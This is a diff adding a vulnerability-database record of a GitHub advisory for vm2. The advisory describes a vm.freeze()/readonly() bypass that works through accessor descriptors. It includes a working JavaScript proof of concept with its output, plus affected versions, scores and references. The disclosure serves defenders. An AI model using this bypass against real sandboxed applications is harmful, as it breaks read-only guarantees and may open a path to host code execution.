@@ -1,0 +1,153 @@
+advisory_id: GHSA-633r-hq9m-c4ff
+datasource_id: github_osv/GHSA-633r-hq9m-c4ff
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-633r-hq9m-c4ff/GHSA-633r-hq9m-c4ff.json
+aliases:
+  - CVE-2026-92949
+summary: |
+  vm2: vm.freeze()/vm.readonly() bypass via accessor descriptor
+  ### Summary
+  Untrusted JavaScript running inside `new VM().run()` / `new NodeVM().run()` can bypass `vm.freeze()` / `vm.readonly()` and mutate a host object the embedder explicitly marked read-only - the documented contract is "prevent sandboxed scripts from adding, changing, or deleting properties". If the frozen host object has an accessor (get/set) own-property, the sandbox can read the host setter back out via `Object.getOwnPropertyDescriptor()` and call it directly; the call lands in `BaseHandler.apply` which unwraps the readonly proxy to the raw host object and runs the host setter against it. No non-default `VM`/`NodeVM` options are required; the only precondition is that the embedder froze an object whose shape includes an accessor property. A second route to the same sink exists via `__lookupSetter__`.
+
+  ### PoC
+  ```js
+  // poc.js
+  'use strict';
+  const { VM } = require('vm2');
+
+  let _level = 'safe';
+  const hostConfig = Object.defineProperty({}, 'level', {
+    get() { return _level; },
+    set(v) { _level = String(v); },
+    enumerable: true, configurable: true,
+  });
+
+  const vm = new VM();
+  vm.freeze(hostConfig, 'cfg');
+
+  // Baseline - documented barriers hold:
+  vm.run(`cfg.level = 'via-set';`);
+  vm.run(`try { Object.defineProperty(cfg, 'level', {value: 'via-dP'}); } catch (e) {}`);
+  console.log('after [[Set]]/defineProperty:', _level);   // → "safe"
+
+  // Bypass - sandbox mutates host via accessor descriptor:
+  vm.run(`
+    const d = Object.getOwnPropertyDescriptor(cfg, 'level');
+    d.set.call(cfg, 'PWNED');
+  `);
+  console.log('after getOwnPropertyDescriptor→set.call:', _level);   // → "PWNED"
+
+  // Variant - same sink via __lookupSetter__:
+  vm.run(`cfg.__lookupSetter__('level').call(cfg, 'PWNED-2');`);
+  console.log('after __lookupSetter__:', _level);   // → "PWNED-2"
+  ```
+
+  ```sh
+  node poc.js
+  ```
+
+  Observed output:
+
+  ```
+  after [[Set]]/defineProperty: safe
+  after getOwnPropertyDescriptor→set.call: PWNED
+  after __lookupSetter__: PWNED-2
+  ```
+
+  The first line shows `ReadOnlyHandler`'s documented traps work; the next two show the sandbox mutated the host-side `_level` despite `vm.freeze()`.
+
+
+
+  ### Impact
+  A sandboxed script can mutate any accessor-backed property on any host object the embedder exposed via `vm.freeze()` / `vm.readonly()`, defeating the read-only contract. Data properties are not affected (`ReadOnlyHandler.set` / `.defineProperty` block those correctly). This is not a generic sandbox escape on its own; severity depends on what the embedder froze. If a frozen object's setter feeds into host control flow (e.g. `set scriptPath(v)`, `set handler(fn)`), this becomes a stepping-stone to host code execution in that embedder.
+
+  **Preconditions**: embedder calls `vm.freeze()`/`vm.readonly()` on a host object that has at least one accessor own-property. Default `VM`/`NodeVM` options otherwise.
+  **Blast radius**: integrity of the specific frozen host object(s); downstream impact is embedder-defined.
+  **Persistence**: as persistent as the host object (typically process-lifetime).
+impacted_packages:
+  - purl: pkg:npm/vm2
+    affected_versions: vers:npm/>=3.9.6|<=3.11.6
+    fixed_versions: vers:npm/3.11.7
+    affected_packages:
+      - pkg:npm/vm2@3.9.6
+      - pkg:npm/vm2@3.9.7
+      - pkg:npm/vm2@3.9.8
+      - pkg:npm/vm2@3.9.9
+      - pkg:npm/vm2@3.9.10
+      - pkg:npm/vm2@3.9.11
+      - pkg:npm/vm2@3.9.12
+      - pkg:npm/vm2@3.9.13
+      - pkg:npm/vm2@3.9.14
+      - pkg:npm/vm2@3.9.15
+      - pkg:npm/vm2@3.9.16
+      - pkg:npm/vm2@3.9.17
+      - pkg:npm/vm2@3.9.18
+      - pkg:npm/vm2@3.9.19
+      - pkg:npm/vm2@3.10.0
+      - pkg:npm/vm2@3.10.1
+      - pkg:npm/vm2@3.10.2
+      - pkg:npm/vm2@3.10.3
+      - pkg:npm/vm2@3.10.4
+      - pkg:npm/vm2@3.10.5
+      - pkg:npm/vm2@3.11.0
+      - pkg:npm/vm2@3.11.1
+      - pkg:npm/vm2@3.11.2
+      - pkg:npm/vm2@3.11.3
+      - pkg:npm/vm2@3.11.4
+      - pkg:npm/vm2@3.11.5
+      - pkg:npm/vm2@3.11.6
+    fixed_packages:
+      - pkg:npm/vm2@3.11.7
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/patriksimek/vm2
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/patriksimek/vm2
+        commit: d6ef73bd46488102dae8f4bc35f3f3c0eba2ea64
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '4.0'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:C/C:N/I:L/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-633r-hq9m-c4ff/GHSA-633r-hq9m-c4ff.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-471
+  - CWE-693
+references:
+  - url: https://github.com/patriksimek/vm2
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/commit/d6ef73bd46488102dae8f4bc35f3f3c0eba2ea64
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/releases/tag/v3.11.7
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-92949
+    reference_type:
+    reference_id: CVE-2026-92949
+  - url: https://github.com/patriksimek/vm2/security/advisories/GHSA-633r-hq9m-c4ff
+    reference_type: advisory
+    reference_id: GHSA-633r-hq9m-c4ff
+  - url: https://www.vulncheck.com/advisories/vm2-3.9.6-before-3.11.7-sandbox-bypass-via-accessor-descriptor
+    reference_type: advisory
+    reference_id: vm2-3.9.6-before-3.11.7-sandbox-bypass-via-accessor-descriptor
+exploits: []
+status: Published
+date_published: '2026-10-01 15:35:25+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '3.6'
+  risk_score: '1.8'
